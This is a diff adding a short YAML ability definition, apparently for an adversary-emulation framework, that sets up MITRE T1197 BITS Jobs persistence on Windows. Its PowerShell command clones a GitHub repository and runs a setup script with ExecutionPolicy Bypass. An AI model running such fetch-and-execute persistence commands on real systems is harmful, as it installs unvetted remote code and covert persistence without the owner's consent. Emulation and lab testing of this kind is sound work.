@@ -1,0 +1,16 @@
+id: t1197-bits-jobs-persistence
+name: T1197 BITS Jobs Setup
+description: Creates a persistent BITS job with NotifyCmdLine payload for T1197
+tactic: persistence
+technique_id: T1197
+technique_name: BITS Jobs
+sub_technique: ""
+tag: "mitre"
+executors:
+  - name: psh
+    platform: windows
+    command: |
+      if (-not (Test-Path "C:\Temp\PE-challenges")) { git clone https://github.com/hacktifytechnologies/Persistence "C:\Temp\PE-challenges" } else { git -C "C:\Temp\PE-challenges" pull --quiet }
+      powershell -ExecutionPolicy Bypass -File "C:\Temp\PE-challenges\T1197-BITS_Jobs_Persistence\setup.ps1"
+    payloads: []
+    parsers: []
